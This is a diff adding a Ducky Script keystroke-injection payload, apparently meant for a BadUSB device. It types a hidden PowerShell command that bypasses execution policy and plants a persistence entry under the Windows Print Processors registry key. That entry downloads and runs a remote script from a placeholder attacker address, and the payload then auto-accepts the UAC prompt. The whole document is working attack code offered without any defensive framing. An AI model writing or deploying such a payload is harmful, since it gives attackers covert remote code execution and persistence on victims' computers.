@@ -1,0 +1,12 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$k='HKLM:\SYSTEM\CurrentControlSet\Control\Print\Environments\Windows x64\Print
+STRING  Processors';New-Item ($k+'\p') -Force|Out-Null;Set-ItemProperty ($k+'\p') Driver 'powershell
+STRING  -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'"
+ENTER
+DELAY 2500
+ALT y
